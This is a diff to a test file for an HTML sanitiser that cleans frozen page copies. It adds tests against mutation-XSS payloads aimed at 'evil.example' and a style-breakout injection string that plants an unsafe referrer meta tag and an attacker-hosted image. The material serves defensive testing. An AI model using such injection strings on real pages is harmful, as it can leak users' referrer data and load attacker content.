@@ -1,5 +1,6 @@
 import { describe, expect, test } from "bun:test";
 import { applyEdits, cleanPageCopy, describePage, MOCKUP_LIMITS, parseEdits, parsePageCopy, prioritizeMockupStyles, sanitizeHtml, type MockupEdit } from "../src/index.ts";
+import { mxssPayloads } from "./mxss-payloads.ts";
 
 /** A page copy as freezing leaves it: every body element numbered in document order. */
 function copy(body: string, head = "<style>p { color: red }</style>"): Document {
@@ -171,9 +172,11 @@ describe("cleanPageCopy", () => {
   const all = (root: Element): Element[] =>
     [root, ...Array.from(root.querySelectorAll("*"))].flatMap((element) => (element.localName === "template" ? [element, ...Array.from((element as HTMLTemplateElement).content.children).flatMap(all)] : [element]));
 
+  /** The copy as its frame will show it. */
+  const shown = (html: string, base: string | null) => parse(cleanPageCopy(parse(html), base));
+
   test("leaves nothing that could run, navigate, submit, or set the referrer policy", () => {
-    const doc = parse(hostile);
-    cleanPageCopy(doc, "https://v-abcdefghijklmnopqrstuvwxyz.review.example/pilot");
+    const doc = shown(hostile, "https://v-abcdefghijklmnopqrstuvwxyz.review.example/pilot");
     const elements = all(doc.documentElement);
 
     expect(elements.filter((element) => ["script", "noscript", "iframe", "object", "embed", "set"].includes(element.localName))).toEqual([]);
@@ -188,8 +191,7 @@ describe("cleanPageCopy", () => {
   });
 
   test("keeps what the copy looks like", () => {
-    const doc = parse(hostile);
-    cleanPageCopy(doc, null);
+    const doc = shown(hostile, null);
 
     expect(doc.querySelector("style")!.textContent).toBe(".keep { color: red }");
     expect(doc.querySelector('meta[name="viewport"]')!.getAttribute("content")).toBe("width=device-width");
@@ -203,11 +205,45 @@ describe("cleanPageCopy", () => {
   });
 
   test("a copy without a base gets none unless one is given", () => {
-    const doc = parse("<p>plain</p>");
-    cleanPageCopy(doc, null);
-    expect(doc.querySelector("base")).toBeNull();
-    cleanPageCopy(doc, "javascript:x");
-    expect(doc.querySelector("base")).toBeNull();
+    expect(shown("<p>plain</p>", null).querySelector("base")).toBeNull();
+    expect(shown("<p>plain</p>", "javascript:x").querySelector("base")).toBeNull();
+  });
+
+  /** `<meta name="referrer">` tags that would set a policy. */
+  const liveReferrer = (doc: Document) => Array.from(doc.querySelectorAll('meta[name="referrer" i]')).filter((meta) => meta.getAttribute("content"));
+
+  // happy-dom's parser isn't a browser's, so these show the output settles; apps/web/scripts/check-copy-referrer.ts shows Chrome's.
+  test.each(Object.entries(mxssPayloads("https://evil.example")))("a copy that changes when parsed again (%s) is shown as cleaned", (_, body) => {
+    const html = cleanPageCopy(parse(`<!DOCTYPE html><html><head></head><body>${body}</body></html>`), null);
+    expect(liveReferrer(parse(html))).toEqual([]);
+    expect(cleanPageCopy(parse(html), null)).toBe(html);
+  });
+
+  test("text set in a style element by a change can't come back as markup", () => {
+    const doc = parse('<!DOCTYPE html><html><head></head><body data-critiqs-node="1"><style data-critiqs-node="2">p { color: red }</style></body></html>');
+    expect(applyEdits(doc, [{ kind: "text", node: 2, text: '</style><meta name="referrer" content="unsafe-url"><img src="https://evil.example/x.png">' }]).skipped).toEqual([]);
+    // Written out as is, the next parse would read the meta tag.
+    expect(liveReferrer(parse(doc.documentElement.outerHTML))).toHaveLength(1);
+
+    const html = cleanPageCopy(doc, null);
+    expect(liveReferrer(parse(html))).toEqual([]);
+    expect(cleanPageCopy(parse(html), null)).toBe(html);
+  });
+
+  test("a copy with nothing to clean comes back as it was", () => {
+    const copy = [
+      '<!DOCTYPE html><html lang="en" class="dark"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width">',
+      '<title>Orders</title><link rel="stylesheet" href="https://cdn.example/site.css"><link rel="stylesheet" href="https://fonts.example/css2?family=Inter">',
+      '<style>@font-face { font-family: "Brand"; src: url("/fonts/brand.woff2") format("woff2"); } h1 { font-family: Brand; }</style></head>',
+      '<body data-critiqs-node="1"><h1 data-critiqs-node="2">Orders &amp; returns</h1>',
+      '<img src="/logo.png" alt="Logo" data-critiqs-node="3"><img src="data:image/png;base64,iVBORw0KGgo=" alt="" data-critiqs-node="4">',
+      '<form method="post" data-critiqs-node="5"><input name="q" value="shoes &amp; socks" data-critiqs-node="6"><input type="checkbox" checked="" data-critiqs-node="7">',
+      '<textarea data-critiqs-node="8">Line one\n&lt;b&gt;not bold&lt;/b&gt;</textarea><select data-critiqs-node="9"><option data-critiqs-node="10">A</option><option selected="" data-critiqs-node="11">B</option></select></form>',
+      '<svg viewBox="0 0 24 24" data-critiqs-node="12"><path d="M0 0h24v24H0z" data-critiqs-node="13"></path></svg>',
+      '<math data-critiqs-node="14"><mi data-critiqs-node="15">x</mi><mo data-critiqs-node="16">=</mo><mn data-critiqs-node="17">2</mn></math>',
+      '<pre data-critiqs-node="18">  indented</pre></body></html>',
+    ].join("");
+    expect(cleanPageCopy(parse(copy), null)).toBe(copy);
   });
 });
 
